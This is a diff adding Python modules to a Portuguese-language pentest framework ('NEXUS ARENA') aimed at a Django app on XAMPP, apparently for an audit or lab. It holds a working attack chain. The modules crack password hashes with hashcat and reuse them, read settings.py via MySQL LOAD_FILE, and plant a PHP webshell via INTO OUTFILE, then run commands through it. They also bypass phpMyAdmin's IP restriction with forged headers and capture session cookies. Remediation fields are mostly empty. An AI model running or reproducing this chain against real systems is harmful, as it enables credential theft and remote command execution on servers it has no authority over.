+            tipo = ("pbkdf2_sha256 (Django)" if cifradas[0][1].startswith("pbkdf2_")
+                    else cifradas[0][1][:6])
+            f.append(common.achado(
+                "medio", f"Passwords com hash em {tab}", f"{len(cifradas)} registos, formato {tipo}",
+                "Exige cracking offline; o formato Ã© o do Django e o custo Ã© o das "
+                "iteraÃ§Ãµes (1.500.000 aqui).",
+                explorar=["hashcat -m 10000 h.txt rockyou.txt -O -w 3"],
+                corrigir=""))
+
+            if shutil.which("hashcat"):
+                pot = os.path.join(ctx.sess_dir, "evidencias", "M19.pot")
+                arq = os.path.join(ctx.sess_dir, "evidencias", "M19_hashes.txt")
+                with open(arq, "w", encoding="utf-8") as fh:
+                    fh.write("\n".join(h for _, h in cifradas) + "\n")
+                wl = os.path.join(os.path.dirname(os.path.dirname(
+                    os.path.abspath(__file__))), "wordlists", "passwords.txt")
+                common.sh(["hashcat", "-m", "10000", "-a", "0", arq, wl,
+                           "--potfile-path", pot, "-O", "-w", "3", "--force",
+                           "--quiet"], timeout=180)
+                _, mostrados, _ = common.sh(
+                    ["hashcat", "-m", "10000", arq, "--show", "--potfile-path", pot],
+                    timeout=60)
+                crack = [l.split(":") for l in _s(mostrados).splitlines() if ":" in l]
+                out.append(f"\n>>> cracking: {len(crack)}/{len(cifradas)}")
+                for h, p in crack:
+                    nick = next((n for n, hh in cifradas if hh == h), "?")
+                    out.append(f"  {nick} -> {p}")
+                if crack:
+                    nick = next((n for n, hh in cifradas if hh == crack[0][0]), "?")
+                    ctx.state["creds"] = (nick, crack[0][1])
+                    f.append(common.achado(
+                        "crit", f"Hash quebrado: {nick}",
+                        f"{len(crack)} de {len(cifradas)} passwords recuperadas por dicionÃ¡rio",
+                        "A conta fica utilizÃ¡vel na app; a password pode valer noutros serviÃ§os.",
+                        explorar=[f"curl -c j -s {ctx.base_url}/login/ >/dev/null",
+                                  f"curl -b j -X POST {ctx.base_url}/login/ "
+                                  f"-d 'csrfmiddlewaretoken=TOKEN&nickname={nick}&password={crack[0][1]}'"],
+                        corrigir=""))
+
+    # ---- escrita em disco e RCE
+    base_http = f"http://{ctx.target}:{config.XAMPP_PORTS[0]}"
+    _, docroot = "", ""
+    rc, vh = _mysql(ctx, user, pw,
+                    "SELECT LOAD_FILE('C:/xampp/apache/conf/extra/httpd-vhosts.conf');")
+    m = re.search(r"DocumentRoot\s+\"?([A-Za-z]:[^\s\"]+)", vh or "")
+    docroot = m.group(1).replace("\\", "/") if m else "C:/xampp/htdocs"
+    out.append(f"\n>>> DocumentRoot detectado: {docroot}")
+
+    for alvo_cfg in (f"{docroot}/nexus_arena/settings.py",
+                     f"{docroot}/nexus_arena/nexus_arena/settings.py"):
+        rc, txt = _mysql(ctx, user, pw, f"SELECT LOAD_FILE('{alvo_cfg}');")
+        if rc == 0 and "DATABASES" in (txt or ""):
+            ctx.evidencia("M19_settings.py", txt)
+            out.append(f"LOAD_FILE {alvo_cfg} -> {len(txt)}B")
+            f.append(common.achado(
+                "alto", "settings.py legÃ­vel por SQL (LOAD_FILE)", alvo_cfg,
+                "SECRET_KEY, credenciais de BD e ALLOWED_HOSTS em claro.",
+                explorar=[f"mysql -h {ctx.target} -u {user} -e \"SELECT LOAD_FILE('{alvo_cfg}');\""],
+                corrigir=""))
+            break
+
+    marca = f"nx{int(time.time())}"
+    rc, t = _mysql(ctx, user, pw, f"SELECT '{marca}' INTO OUTFILE '{docroot}/{marca}.txt';")
+    out.append(f"INTO OUTFILE -> rc={rc} {_primeira(t)}")
+    if rc == 0:
+        r = common.http(f"{base_http}/{marca}.txt", host_header=None)
+        if marca in r["body"]:
+            f.append(common.achado(
+                "crit", "Escrita arbitrÃ¡ria em disco via MySQL (INTO OUTFILE)",
+                f"{docroot}/{marca}.txt criado e servido por HTTP",
+                "A BD escreve no document root: caminho directo para webshell.",
+                explorar=[f"mysql -h {ctx.target} -u {user} -e "
+                          f"'SELECT '{marca}' INTO OUTFILE ''{docroot}/x.txt'';'"],
+                corrigir=""))
+
+            shell = "<?php system($_GET['c']); ?>"
+            php = f"{docroot}/nx.php"
+            rc2, t2 = _mysql(ctx, user, pw,
+                             f"SELECT 0x{shell.encode().hex()} INTO OUTFILE '{php}';")
+            out.append(f"nx.php -> rc={rc2} {_primeira(t2)}")
+            if rc2 == 0:
+                r = common.http(f"{base_http}/nx.php?c=echo+NXOK", host_header=None)
+                corpo = " ".join(re.sub(r"<[^>]+>", " ", r["body"]).split())
+                out.append(f"  resposta: {corpo[:200]}")
+                if "NXOK" in r["body"]:
+                    saida = common.http(f"{base_http}/nx.php?c=whoami",
+                                        host_header=None)["body"].strip()
+                    out.append(f"  whoami = {saida[:60]!r}")
+                    f.append(common.achado(
+                        "crit", "ExecuÃ§Ã£o remota de comandos (webshell activa)",
+                        f"GET /nx.php?c=whoami -> {saida[:60]}",
+                        "Controlo do SO com as permissÃµes do Apache.",
+                        explorar=[f"curl '{base_http}/nx.php?c=whoami'",
+                                  f"curl '{base_http}/nx.php?c=type+{docroot}/nexus_arena/settings.py'"],
+                        corrigir=""))
+                else:
+                    f.append(common.achado(
+                        "alto", "Webshell escrita mas PHP nÃ£o executa",
+                        f"nx.php criado; resposta: {corpo[:160]}",
+                        "Escrita confirmada, execuÃ§Ã£o ainda nÃ£o. Falta acertar a sintaxe "
+                        "do payload ou o Apache nÃ£o mapeia .php nesse directÃ³rio.",
+                        explorar=[f"curl '{base_http}/nx.php?c=whoami'",
+                                  f"curl '{base_http}/{marca}.txt'"],
+                        corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m20_xampp.py
+# ==========================================================
+"""M20 â€” XAMPP, phpMyAdmin e bypass de restriÃ§Ã£o por IP."""
+
+import re
+
+from lib import common, config
+
+META = {"id": "M20"}
+
+CAMINHOS = ["/xampp/", "/dashboard/", "/phpmyadmin/", "/security/", "/applications.html",
+            "/img/", "/phpinfo.php", "/server-status", "/webalizer/"]
+BYPASS = ("X-Forwarded-For", "X-Real-IP", "Client-IP", "X-Client-IP")
+
+
+def run(ctx):
+    out, f = [], []
+    dash, apps, pma, listagem = [], [], {}
+
+    for porta in config.XAMPP_PORTS:
+        if not common.tcp_open(ctx.target, porta):
+            out.append(f"porta {porta} fechada")
+            continue
+        for c in CAMINHOS:
+            r = common.http(ctx.xampp(c, porta), host_header=None, follow=False)
+            out.append(f"{porta} {r['status']:3} {len(r['body']):6}B {c}")
+
+            if c == "/dashboard/" and r["status"] == 200:
+                dash.append(str(porta))
+            elif c == "/img/" and r["status"] == 200:
+                listagem.append(str(porta))
+            elif c == "/applications.html" and r["status"] == 200:
+                apps.append(str(porta))
+            elif c == "/phpmyadmin/":
+                if r["status"] == 200:
+                    pma[porta] = "aberto"
+                elif r["status"] == 403:
+                    ok = []
+                    for h in BYPASS:
+                        rb = common.http(ctx.xampp(c, porta),
+                                         extra_headers={h: "127.0.0.1"}, follow=False)
+                        out.append(f"  bypass {h}: {rb['status']}")
+                        if rb["status"] == 200:
+                            ok.append(h)
+                    pma[porta] = ok or "bloqueado"
+
+    if listagem:
+        f.append(common.achado(
+            "baixo", f"Listagem de directÃ³rio em /img/ ({', '.join(listagem)})",
+            "200 com Ã­ndice de ficheiros", "InventÃ¡rio de imagens e nomes internos",
+            explorar=[f"curl -s http://{ctx.target}:{listagem[0]}/img/"],
+            corrigir=""))
+        
+    if dash:
+        f.append(common.achado(
+            "medio", f"Dashboard XAMPP acessÃ­vel ({', '.join(dash)})",
+            "200 em /dashboard/ â€” stack e estado dos serviÃ§os expostos",
+            "Ponto de partida: revela phpMyAdmin, phpinfo e o htdocs.",
+            explorar=[f"curl -s http://{ctx.target}:{p}/dashboard/" for p in dash],
+            corrigir=""))
+
+    for porta, estado in pma.items():
+        if estado == "aberto":
+            f.append(common.achado(
+                "alto", f"phpMyAdmin aberto na porta {porta}",
+                "formulÃ¡rio de login acessÃ­vel",
+                "Interface web Ã  BD; com root sem password Ã© dump total pelo browser.",
+                explorar=[f"firefox http://{ctx.target}:{porta}/phpmyadmin/  # root / vazio"],
+                corrigir=""))
+        elif isinstance(estado, list):
+            f.append(common.achado(
+                "alto", f"phpMyAdmin bloqueado mas contornÃ¡vel na porta {porta}",
+                "bypass por " + ", ".join(estado) + " devolve 200",
+                "A restriÃ§Ã£o Ã© por IP de origem e cede a cabeÃ§alho forjado.",
+                explorar=[f"curl -s -H '{estado[0]}: 127.0.0.1' "
+                          f"http://{ctx.target}:{porta}/phpmyadmin/"],
+                corrigir=""))
+        else:
+            f.append(common.achado(
+                "medio", f"phpMyAdmin existe mas barrado (403) na porta {porta}",
+                "403 Forbidden; cabeÃ§alhos de bypass tambÃ©m 403",
+                "Barreira apenas por IP: cede com tÃºnel SSH ou shell no host.",
+                explorar=[f"ssh -L 8080:127.0.0.1:{porta} utilizador@{ctx.target}  # se a 22 estiver aberta",
+                          "# alternativa jÃ¡ provada: mysql -h ... -u root (M19)"],
+                corrigir=""))
+
+    if apps:
+        f.append(common.achado(
+            "baixo", f"Lista de aplicaÃ§Ãµes XAMPP exposta ({', '.join(apps)})",
+            "/applications.html -> 200", "InventÃ¡rio das ferramentas instaladas",
+            explorar=[f"curl -s http://{ctx.target}:{apps[0]}/applications.html"],
+            corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m21_nikto.py
+# ==========================================================
+"""M21 â€” nikto."""
+
+import shutil
+
+from lib import common
+
+META = {"id": "M21"}
+
+
+def run(ctx):
+    if not shutil.which("nikto"):
+        return common.resultado("nikto ausente", [common.achado(
+            "info", "nikto nÃ£o instalado", "apt install nikto", "",
+            explorar=[], corrigir="")])
+
+    cmd = ["nikto", "-h", ctx.host, "-p", str(ctx.port), "-nointeractive",
+           "-ask", "no", "-nolookup", "-maxtime", "120s", "-Tuning", "123b"]
+    ctx.cmd(" ".join(cmd))
+    _, out, _ = common.sh(cmd, timeout=180)
+    out = str(out or "")
+
+    if "Unable to connect" in out:
+        return common.resultado(out, [common.achado(
+            "baixo", "nikto nÃ£o ligou", f"{ctx.host}:{ctx.port} inacessÃ­vel",
+            "Cobertura genÃ©rica em falta",
+            explorar=[f"nikto -h {ctx.host} -p {ctx.port}"], corrigir="")])
+
+    itens = [l.strip() for l in out.splitlines()
+             if l.strip().startswith("+ [") and "Suggested security header" not in l
+             and "SilverStream" not in l and "might be interesting" not in l]
+    headers = [l.strip() for l in out.splitlines() if "Suggested security header" in l]
+    f = []
+    if itens:
+        f.append(common.achado(
+            "medio", f"{len(itens)} observaÃ§Ãµes do nikto", itens[0][:200],
+            "Detalhes de configuraÃ§Ã£o do servidor (ver log).",
+            explorar=[f"nikto -h {ctx.host} -p {ctx.port} -Tuning 123b"],
+            corrigir=""))
+    if headers:
+        f.append(common.achado(
+            "baixo", f"{len(headers)} cabeÃ§alhos de seguranÃ§a em falta (nikto)",
+            ", ".join(h.split("missing:")[1].split(".")[0].strip() for h in headers),
+            "Confirma por ferramenta independente o que M05 jÃ¡ aponta.",
+            explorar=[], corrigir=""))
+    return common.resultado(out, f)
+
+# ==========================================================
+# FICHEIRO: modules\m22_report.py
+# ==========================================================
+"""M22 â€” relatÃ³rio consolidado (HTML interativo, Markdown e resumo TXT)."""
+
+import csv
+import html
+import os
+import re
+from datetime import datetime
+
+from lib import common
+
+META = {"id": "M22"}
+
+PESO = {"crit": 25, "alto": 10, "medio": 4, "baixo": 1, "info": 0}
+ORDEM = ["crit", "alto", "medio", "baixo", "info"]
+LABEL = {
+    "crit": "CrÃ­tico",
+    "alto": "Alto",
+    "medio": "MÃ©dio",
+    "baixo": "Baixo",
+    "info": "Info",
+}
+
+
+def _chave(t):
+    return re.sub(r"[^a-zÃ -Ãº ]+", " ", (t or "").lower()).strip()
+
+
+def _dedup(linhas):
+    vistos, saida = set(), []
+    for l in linhas:
+        k = (l.get("modulo"), _chave(l.get("titulo")))
+        if k in vistos:
+            continue
+        vistos.add(k)
+        saida.append(l)
+    return saida
+
+
+def run(ctx):
+    csv_path = os.path.join(ctx.sess_dir, "resultados.csv")
+    with open(csv_path, newline="", encoding="utf-8") as fh:
+        linhas = _dedup([l for l in csv.DictReader(fh) if l.get("modulo") != "M22"])
+
+    contagem = {s: sum(1 for l in linhas if l.get("severidade") == s) for s in ORDEM}
+    graves = [l for l in linhas if l.get("severidade") != "info"]
+    score = min(100, sum(PESO.get(l.get("severidade"), 0) for l in graves))
+    banda = (
+        "CRÃTICO" if score >= 60 else
+        "ALTO" if score >= 35 else
+        "MÃ‰DIO" if score >= 15 else
+        "BAIXO"
+    )
+    cor_banda = (
+        "#ef4444" if score >= 60 else
+        "#f97316" if score >= 35 else
+        "#eab308" if score >= 15 else
+        "#22c55e"
+    )
+    data_rel = datetime.now().strftime("%Y-%m-%d %H:%M")
+
+    # ------------------------------------------------------------------
+    # 1. Markdown (relatorio.md)
+    # ------------------------------------------------------------------
+    md = [
+        f"# RelatÃ³rio de Auditoria â€” NEXUS ARENA",
+        "",
+        f"- **Alvo:** `{ctx.base_url}`",
+        f"- **Data:** {data_rel}",
+        f"- **Ãndice de Risco:** **{score}/100 ({banda})**",
+        f"- **SessÃ£o:** `{os.path.basename(ctx.sess_dir)}`",
+        "",
+        "## Resumo por Severidade",
+        "",
+        "| Severidade | Quantidade |",
+        "| :--- | :---: |",
+    ]
+    for s in ORDEM:
+        md.append(f"| {LABEL[s]} | {contagem[s]} |")
+    md.append("")
+
+    plano = []
+    for sev in ORDEM:
+        grupo = [l for l in linhas if l.get("severidade") == sev]
+        if not grupo:
+            continue
+        md += [f"## {LABEL[sev].upper()} ({len(grupo)})", ""]
+        for l in grupo:
+            md += [
+                f"### {l['modulo']} â€” {l['titulo']}",
+                f"- **EvidÃªncia:** {l['evidencia'] or '-'}",
+                f"- **Impacto:** {l['impacto'] or '-'}",
+            ]
+            if l.get("exploracao"):
+                md.append("- **ReferÃªncia / VerificaÃ§Ã£o:**")
+                for e in l["exploracao"].split(" ; "):
+                    if e.strip():
+                        md += ["  ```", f"  {e.strip()}", "  ```"]
+            if l.get("correcao"):
+                md.append(f"- **RecomendaÃ§Ã£o:** {l['correcao']}")
+            md.append("")
+            if sev in ("crit", "alto") and l.get("correcao"):
+                plano.append(f"{len(plano) + 1}. [{sev.upper()}] {l['modulo']} â€” {l['titulo']}")
+
+    if plano:
+        md += ["## Prioridades de RemediaÃ§Ã£o", ""] + plano + [""]
+
+    md_path = os.path.join(ctx.sess_dir, "relatorio.md")
+    with open(md_path, "w", encoding="utf-8") as fh:
+        fh.write("\n".join(md))
+
+    # ------------------------------------------------------------------
+    # 2. HTML Interativo (relatorio.html)
+    # ------------------------------------------------------------------
+    cards_html = []
+    for sev in ORDEM:
+        for l in [x for x in linhas if x.get("severidade") == sev]:
+            evid = html.escape(l.get("evidencia") or "-")
+            imp = html.escape(l.get("impacto") or "-")
+            corr = html.escape(l.get("correcao") or "-")
+            exp = html.escape(l.get("exploracao") or "")
+            mod = html.escape(l.get("modulo") or "")
+            tit = html.escape(l.get("titulo") or "")
+            bloco_exp = (
+                f"<details><summary>Ver referÃªncia tÃ©cnica</summary>"
+                f"<pre>{exp}</pre></details>"
+                if exp.strip() else ""
+            )
+            cards_html.append(f"""
+            <article class="card {sev}" data-sev="{sev}" data-text="{(mod + ' ' + tit + ' ' + evid).lower()}">
+              <div class="card-head">
+                <span class="pill {sev}">{LABEL[sev].upper()}</span>
+                <span class="mod">{mod}</span>
+                <h3>{tit}</h3>
+              </div>
+              <div class="grid-info">
+                <div><strong>EvidÃªncia</strong><p>{evid}</p></div>
+                <div><strong>Impacto</strong><p>{imp}</p></div>
+              </div>
+              <div class="fix"><strong>RecomendaÃ§Ã£o:</strong> {corr}</div>
+              {bloco_exp}
+            </article>""")
+
+    doc = f"""<!doctype html>
+<html lang="pt">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>RelatÃ³rio NEXUS ARENA â€” {html.escape(ctx.base_url)}</title>
+<style>
+  :root {{
+    --bg: #0b1120; --surface: #111827; --surface2: #1e293b;
+    --text: #f1f5f9; --muted: #94a3b8; --border: #334155;
+    --crit: #ef4444; --alto: #f97316; --medio: #eab308; --baixo: #38bdf8; --info: #64748b;
+  }}
+  * {{ box-sizing: border-box; }}
+  body {{
+    font-family: system-ui, -apple-system, Segoe UI, Roboto, sans-serif;
+    background: var(--bg); color: var(--text);
+    margin: 0; padding: 32px 20px; line-height: 1.5;
+  }}
+  .wrap {{ max-width: 1020px; margin: 0 auto; }}
+  header {{
+    background: var(--surface); border: 1px solid var(--border);
+    border-radius: 14px; padding: 24px 28px; margin-bottom: 20px;
+    display: flex; flex-wrap: wrap; justify-content: space-between; gap: 20px; align-items: center;
+  }}
+  h1 {{ margin: 0 0 6px; font-size: 24px; letter-spacing: .3px; }}
+  .meta {{ color: var(--muted); font-size: 13px; }}
+  .meta code {{ color: #e2e8f0; background: var(--surface2); padding: 2px 6px; border-radius: 5px; }}
+  .risk-box {{ min-width: 240px; text-align: right; }}
+  .risk-num {{ font-size: 28px; font-weight: 800; color: {cor_banda}; }}
+  .bar {{ height: 8px; background: var(--surface2); border-radius: 99px; overflow: hidden; margin-top: 8px; }}
+  .bar > div {{ height: 100%; width: {score}%; background: {cor_banda}; border-radius: 99px; }}
+  .kpis {{
+    display: grid; grid-template-columns: repeat(auto-fit, minmax(140px, 1fr));
+    gap: 12px; margin-bottom: 20px;
+  }}
+  .kpi {{
+    background: var(--surface); border: 1px solid var(--border);
+    border-top: 3px solid var(--border); border-radius: 10px; padding: 14px 16px;
+  }}
+  .kpi.crit {{ border-top-color: var(--crit); }}
+  .kpi.alto {{ border-top-color: var(--alto); }}
+  .kpi.medio {{ border-top-color: var(--medio); }}
+  .kpi.baixo {{ border-top-color: var(--baixo); }}
+  .kpi.info {{ border-top-color: var(--info); }}
+  .kpi .n {{ font-size: 26px; font-weight: 800; }}
+  .kpi .l {{ font-size: 12px; color: var(--muted); text-transform: uppercase; letter-spacing: .8px; }}
+  .toolbar {{
+    display: flex; flex-wrap: wrap; gap: 8px; align-items: center;
+    justify-content: space-between; margin-bottom: 18px;
+  }}
+  .filters {{ display: flex; flex-wrap: wrap; gap: 6px; }}
+  button.flt {{
+    background: var(--surface); color: var(--text); border: 1px solid var(--border);
+    padding: 6px 12px; border-radius: 8px; cursor: pointer; font-size: 13px;
+  }}
+  button.flt.active {{ background: #2563eb; border-color: #2563eb; }}
+  input.search {{
+    background: var(--surface); color: var(--text); border: 1px solid var(--border);
+    padding: 7px 12px; border-radius: 8px; min-width: 240px; font-size: 13px;
+  }}
+  .card {{
+    background: var(--surface); border: 1px solid var(--border);
+    border-left: 5px solid var(--info); border-radius: 10px;
+    padding: 16px 20px; margin-bottom: 12px;
+  }}
+  .card.crit {{ border-left-color: var(--crit); }}
+  .card.alto {{ border-left-color: var(--alto); }}
+  .card.medio {{ border-left-color: var(--medio); }}
+  .card.baixo {{ border-left-color: var(--baixo); }}
+  .card-head {{ display: flex; flex-wrap: wrap; align-items: center; gap: 10px; margin-bottom: 10px; }}
+  .card-head h3 {{ margin: 0; font-size: 16px; }}
+  .pill {{
+    font-size: 11px; font-weight: 700; padding: 3px 8px; border-radius: 99px;
+    letter-spacing: .6px; background: var(--surface2);
+  }}
+  .pill.crit {{ background: rgba(239,68,68,.2); color: #fca5a5; }}
+  .pill.alto {{ background: rgba(249,115,22,.2); color: #fdba74; }}
+  .pill.medio {{ background: rgba(234,179,8,.2); color: #fde047; }}
+  .pill.baixo {{ background: rgba(56,189,248,.2); color: #7dd3fc; }}
+  .pill.info {{ background: rgba(100,116,139,.25); color: #cbd5e1; }}
+  .mod {{
+    font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+    font-size: 12px; color: var(--muted); background: var(--surface2);
+    padding: 2px 7px; border-radius: 6px;
+  }}
+  .grid-info {{ display: grid; grid-template-columns: repeat(auto-fit, minmax(260px, 1fr)); gap: 12px; }}
+  .grid-info strong {{ font-size: 12px; color: var(--muted); text-transform: uppercase; }}
+  .grid-info p {{ margin: 4px 0 0; font-size: 14px; }}
+  .fix {{
+    margin-top: 12px; padding: 10px 12px; background: rgba(34,197,94,.08);
+    border: 1px solid rgba(34,197,94,.25); border-radius: 8px; font-size: 14px;
+  }}
+  details {{ margin-top: 10px; }}
+  summary {{ cursor: pointer; font-size: 12px; color: var(--muted); }}
+  pre {{
+    background: #020617; color: #cbd5e1; padding: 10px 12px; border-radius: 8px;
+    overflow-x: auto; font-size: 12px; margin: 8px 0 0;
+  }}
+  @media print {{
+    body {{ background: #fff; color: #111; padding: 0; }}
+    header, .kpi, .card {{ background: #fff; border-color: #cbd5e1; break-inside: avoid; }}
+    .toolbar {{ display: none; }}
+    pre {{ background: #f8fafc; color: #0f172a; border: 1px solid #cbd5e1; }}
+  }}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <div>
+      <h1>Auditoria NEXUS ARENA</h1>
+      <div class="meta">
+        Alvo: <code>{html.escape(ctx.base_url)}</code> &nbsp;â€¢&nbsp;
+        Data: {data_rel} &nbsp;â€¢&nbsp;
+        Total de achados: <strong>{len(linhas)}</strong>
+      </div>
+    </div>
+    <div class="risk-box">
+      <div class="risk-num">{score}/100 â€” {banda}</div>
+      <div class="bar"><div></div></div>
+    </div>
+  </header>
+
+  <section class="kpis">
+    <div class="kpi crit"><div class="n">{contagem['crit']}</div><div class="l">CrÃ­tico</div></div>
+    <div class="kpi alto"><div class="n">{contagem['alto']}</div><div class="l">Alto</div></div>
+    <div class="kpi medio"><div class="n">{contagem['medio']}</div><div class="l">MÃ©dio</div></div>
+    <div class="kpi baixo"><div class="n">{contagem['baixo']}</div><div class="l">Baixo</div></div>
+    <div class="kpi info"><div class="n">{contagem['info']}</div><div class="l">Info</div></div>
+  </section>
+
+  <div class="toolbar">
+    <div class="filters">
+      <button class="flt active" onclick="filtrar('all', this)">Todos ({len(linhas)})</button>
+      <button class="flt" onclick="filtrar('crit', this)">CrÃ­tico ({contagem['crit']})</button>
+      <button class="flt" onclick="filtrar('alto', this)">Alto ({contagem['alto']})</button>
+      <button class="flt" onclick="filtrar('medio', this)">MÃ©dio ({contagem['medio']})</button>
+      <button class="flt" onclick="filtrar('baixo', this)">Baixo ({contagem['baixo']})</button>
+      <button class="flt" onclick="filtrar('info', this)">Info ({contagem['info']})</button>
+    </div>
+    <input class="search" type="search" placeholder="Pesquisar mÃ³dulo ou tÃ­tulo..." oninput="pesquisar(this.value)">
+  </div>
+
+  <main id="lista">
+    {''.join(cards_html) or '<p class="meta">Sem achados registados nesta sessÃ£o.</p>'}
+  </main>
+</div>
+
+<script>
+let sevAtual = 'all';
+let textoAtual = '';
+function aplicar() {{
+  document.querySelectorAll('.card').forEach(c => {{
+    const okSev = (sevAtual === 'all' || c.dataset.sev === sevAtual);
+    const okTxt = (!textoAtual || c.dataset.text.includes(textoAtual));
+    c.style.display = (okSev && okTxt) ? '' : 'none';
+  }});
+}}
+function filtrar(sev, btn) {{
+  sevAtual = sev;
+  document.querySelectorAll('.flt').forEach(b => b.classList.remove('active'));
+  btn.classList.add('active');
+  aplicar();
+}}
+function pesquisar(v) {{
+  textoAtual = (v || '').toLowerCase().trim();
+  aplicar();
+}}
+</script>
+</body>
+</html>"""
+
+    html_path = os.path.join(ctx.sess_dir, "relatorio.html")
+    with open(html_path, "w", encoding="utf-8") as fh:
+        fh.write(doc)
+
+    txt_path = os.path.join(ctx.sess_dir, "resumo.txt")
+    with open(txt_path, "w", encoding="utf-8") as fh:
+        fh.write("\n".join([f"Risco: {score}/100 ({banda})"] + plano))
+
+    return common.resultado(
+        "\n".join(md[:45]),
+        [common.achado(
+            "info",
+            f"RelatÃ³rio gerado â€” risco {score}/100 ({banda})",
+            f"{len(graves)} achados com severidade + {len(linhas) - len(graves)} informativos",
+            "RelatÃ³rio disponÃ­vel em HTML, Markdown e TXT.",
+            explorar=[html_path],
+            corrigir="",
+        )],
+    )
+
+# ==========================================================
+# FICHEIRO: modules\m23_post.py
+# ==========================================================
+"""M23 â€” pÃ³s-exploraÃ§Ã£o com credenciais."""
+
+from lib import common
+
+META = {"id": "M23"}
+
+
+def _login(ctx, user, pw):
+    r = common.post_form(ctx, "/login/", {"nickname": user, "password": pw}, follow=False)
+    return any(c.startswith("sessionid") for c in r.get("set_cookie", [])), r
+
+
+def run(ctx):
+    out, f = [], []
+    creds = ctx.state.get("creds")
+    if not creds:
+        ok, _ = _login(ctx, "admin", "password")
+        creds = ("admin", "password") if ok else None
+
+    if not creds:
+        return common.resultado("sem credenciais (corre M17)", [common.achado(
+            "info", "Sem credenciais para pÃ³s-exploraÃ§Ã£o",
+            "M17 nÃ£o encontrou nada", "Cobertura autenticada em falta.",
+            explorar=["correr M17 com lista maior"], corrigir="")])
+
+    user, pw = creds
+    ok, r = _login(ctx, user, pw)
+    out.append(f"login {user}:{pw} -> {'OK' if ok else 'falhou'}")
+    if not ok:
+        f.append(common.achado(
+            "medio", "Credencial nÃ£o aceite no login",
+            f"{user}:{pw[:40]} recusada em POST /login/",
+            "A credencial existe na BD mas o formulÃ¡rio nÃ£o a valida; ou o campo "
+            "nÃ£o Ã© o esperado, ou a password nÃ£o Ã© a coluna usada.",
+            explorar=[f"curl -c j -s {ctx.base_url}/login/ >/dev/null",
+                      f"curl -b j -X POST {ctx.base_url}/login/ -d 'nickname={user}&password=...'"],
+            corrigir=""))
+        return common.resultado("\n".join(out), f)
+
+    sid = next((c for c in r.get("set_cookie", []) if c.startswith("sessionid")), None)
+    if sid:
+        out.append("sessionid obtido: " + sid.split(";")[0])
+        f.append(common.achado(
+            "alto", "SessÃ£o capturada em texto limpo", sid.split(";")[0] + " (reutilizÃ¡vel com curl -b)",
+            "Quem observar a rede reutiliza a conta sem saber a password.",
+            explorar=[f"curl -b 'sessionid=VALOR' {ctx.base_url}/teste/"],
+            corrigir="SESSION_COOKIE_SECURE + HTTPS."))
+
+    for caminho, nome in (("/teste/", "dados internos"), ("/comunidade/", "listagem")):
+        rr = common.http(ctx.url(caminho))
+        out.append(f"{caminho} autenticado -> {rr['status']} ({len(rr['body'])}B)")
+        if rr["status"] == 200:
+            f.append(common.achado("info", f"Acesso autenticado a {nome}",
+                                   f"{caminho} devolve 200 com sessÃ£o",
+                                   "Ãrea autenticada alcanÃ§ada.",
+                                   explorar=[f"curl -b 'sessionid=VALOR' {ctx.base_url}{caminho}"],
+                                   corrigir=""))
+
+    rr = common.http(ctx.url("/logout/"))
+    out.append(f"/logout/ -> {rr['status']}")
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: modules\m24_eol.py
+# ==========================================================
+"""M24 â€” versÃµes e fim de suporte."""
+
+from lib import common, config
+
+META = {"id": "M24"}
+
+
+def run(ctx):
+    out, f = [], []
+    servidores = {}
+
+    for porta in config.XAMPP_PORTS:
+        r = common.http(f"http://{ctx.target}:{porta}/", host_header=None, follow=False)
+        srv = r["headers"].get("Server", "")
+        if srv:
+            servidores.setdefault(srv, []).append(str(porta))
+            out.append(f"porta {porta}: {srv}")
+
+    app = common.http(ctx.url("/"))["headers"].get("Server", "")
+    out.append("aplicaÃ§Ã£o: " + app)
+
+    for chave, motivo in config.EOL.items():
+        if chave.startswith("WSGIServer"):
+            f.append(common.achado(
+                "medio", "Django em servidor de desenvolvimento",
+                f"{motivo} â€” {app[:80]}",
+                "runserver Ã© mono-processo, sem hardening e recarrega com o cÃ³digo.",
+                explorar=["python3 nexus_menu.py --alvo %s:%d --mods M02" % (ctx.host, ctx.port)],
+                corrigir=""))
+            continue
+        for srv, portas in servidores.items():
+            if chave.split()[0].lower() in srv.lower():
+                f.append(common.achado(
+                    "medio", f"{chave} fora de suporte",
+                    f"{motivo} â€” portas {', '.join(portas)}: {srv[:80]}",
+                    "Sem patches novos; CVEs recentes ficam abertos.",
+                    explorar=[f"searchsploit '{chave}'",
+                              f"nmap -p {','.join(portas)} -sV --script http-vuln* {ctx.target}"],
+                    corrigir=""))
+    if not f:
+        f.append(common.achado("info", "VersÃµes sem EOL conhecido", str(servidores),
+                               "", explorar=[], corrigir=""))
+    return common.resultado("\n".join(out), f)
+
+# ==========================================================
+# FICHEIRO: nexus_menu.py
+# ==========================================================
+#!/usr/bin/env python3
+"""NEXUS ARENA v3 â€” orquestrador. Alvo descoberto por M00, achados normalizados."""
+
+import re
+import argparse
+import csv
+import importlib
+import os
+import sys
+import time
+import traceback
+from datetime import datetime
+
+BASE = os.path.dirname(os.path.abspath(__file__))
+sys.path.insert(0, BASE)
+
+from lib import common, config
+from lib.common import Ctx, resultado
+
+PESO = {"crit": 25, "alto": 10, "medio": 4, "baixo": 1, "info": 0}
+SEV_ORDEM = ["crit", "alto", "medio", "baixo", "info"]
+
+COR = {
+    "crit":  "\033[95m",
+    "alto":  "\033[91m",
+    "medio": "\033[93m",
+    "baixo": "\033[94m",
+    "info":  "\033[90m",
+}
+RESET = "\033[0m"
+
+ALIAS_SEV = {
+    "critico": "crit", "crÃ­tico": "crit", "critical": "crit", "critica": "crit",
+    "high": "alto", "alta": "alto",
+    "medium": "medio", "mÃ©dio": "medio", "media": "medio",
+    "low": "baixo", "baixa": "baixo",
+    "informational": "info", "informacao": "info", "informaÃ§Ã£o": "info", "": "info",
+}
+
+CAMPOS = ("sev", "titulo", "evidencia", "impacto", "explorar", "corrigir")
+
+CATALOGO = [
+    ("Alvo", [
+        ("M00", "m00_discover", "Descoberta do alvo na rede"),
+    ]),
+    ("Reconhecimento", [
+        ("M01", "m01_reach",  "Alcance do host / ICMP / rota"),
+        ("M02", "m02_ports",  "Portas, serviÃ§os e versÃµes (nmap)"),
